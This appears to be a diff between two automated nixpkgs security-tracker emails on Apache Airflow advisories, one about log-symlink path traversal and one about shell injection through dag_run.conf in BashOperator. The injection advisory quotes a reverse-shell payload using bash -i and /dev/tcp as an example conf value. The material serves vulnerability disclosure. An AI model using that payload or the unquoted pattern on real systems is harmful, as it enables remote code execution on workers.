@@ -1,31 +1,30 @@
 From: "nixpkgs-security-tracker" <nixpkgs-security-tracker@users.noreply.github.com>
 To: nixpkgs@nixlore.dev
-Subject: Apache Airflow: Arbitrary File Read via Log Symlink following in FileTaskHandler
-Date: Tue, 02 Jun 2026 07:00:48 +0000
-Message-ID: <527008@nixpkgs.nixlore.dev>
+Subject: =?utf-8?q?Apache_Airflow:_BashOperator_Jinja2_injection_via_dag=5Frun.con?= =?utf-8?q?f_=E2=80=94_low-privilege_user_pattern?=
+Date: Tue, 02 Jun 2026 07:00:50 +0000
+Message-ID: <527009@nixpkgs.nixlore.dev>
 List-Id: <nixpkgs.nixlore.dev>
-X-GitHub-URL: https://github.com/NixOS/nixpkgs/issues/527008
+X-GitHub-URL: https://github.com/NixOS/nixpkgs/issues/527009
 X-GitHub-Login: nixpkgs-security-tracker
 MIME-Version: 1.0
 Content-Type: text/plain; charset=UTF-8
 Content-Transfer-Encoding: 8bit
 
-- [CVE-2026-40861](https://nvd.nist.gov/vuln/detail/CVE-2026-40861)
-- [Nixpkgs security tracker issue](https://tracker.security.nixos.org/issues/NIXPKGS-2026-1824)
+- [CVE-2026-42252](https://nvd.nist.gov/vuln/detail/CVE-2026-42252)
+- [Nixpkgs security tracker issue](https://tracker.security.nixos.org/issues/NIXPKGS-2026-1825)
 - affected package maintainers: cc @taranarmo
 
 ## Description
 
-A Dag author could either (a) create a symlink under their task's log directory pointing to an arbitrary file readable by the API server process (read-path attack — e.g. `/etc/passwd` or `airflow.cfg`) or (b) supply a `task_id` containing `..` sequences accepted by the Task SDK's `KEY_REGEX` (write-path attack), and in both cases the FileTaskHandler resolves the log path outside the configured `base_log_folder`, leaking or overwriting arbitrary files. Only affects deployments where the worker log folder is shared with the API server. Users are advised to upgrade to `apache-airflow` 3.2.2 or later. As a defense-in-depth mitigation, deploy the worker and API server with separate log volumes so that worker-controlled paths cannot reach the API server's filesystem.
+Apache Airflow's official documentation at `core-concepts/dag-run.html` ("Passing Parameters when triggering Dags") showed a verbatim `BashOperator(bash_command="echo value: {{ dag_run.conf['conf1'] }}")` example without any quoting / sanitization warning. Dag authors who copied the pattern verbatim into deployments where users had `Dag.can_trigger` permission on the affected Dag (typical multi-team deployments, hosted offerings exposing a trigger API) could be exposed to shell-metacharacter injection via the `conf` field of the trigger API: an authenticated trigger user could supply `"; bash -i >& /dev/tcp/.../9999 0>&1; #"` as a `conf` value and reach an `os.exec` on the worker. This CVE covers the documentation correction in `apache/airflow` PR 64129 — the pattern in the docs example now includes explicit shell-quoting and a safety caveat. Affects deployments whose Dag code was modeled on the pre-correction docs example. Same class as the prior CVE-2025-50213 and CVE-2025-27018 documentation-pattern fixes. Users are advised to upgrade to `apache-airflow` 3.2.2 or later to pick up the corrected documentation shipped with the release.
 
 ## References
 
-- https://github.com/apache/airflow/pull/65325 (`patch`)
-- https://lists.apache.org/thread/823334db2559xjlwt59gpzjz47thnscl (`vendor-advisory`)
-- http://www.openwall.com/lists/oss-security/2026/05/31/1
+- https://github.com/apache/airflow/pull/64129 (`patch`)
+- https://lists.apache.org/thread/8f4sc0rfn154jprmnwtmlst4p9zfw3w7 (`vendor-advisory`)
 
 Affected packages
 - `apache-airflow` (2.7.3@nixos-25.11, 3.2.1@nixos-unstable)
 
 ---
-GitHub: https://github.com/NixOS/nixpkgs/issues/527008
+GitHub: https://github.com/NixOS/nixpkgs/issues/527009
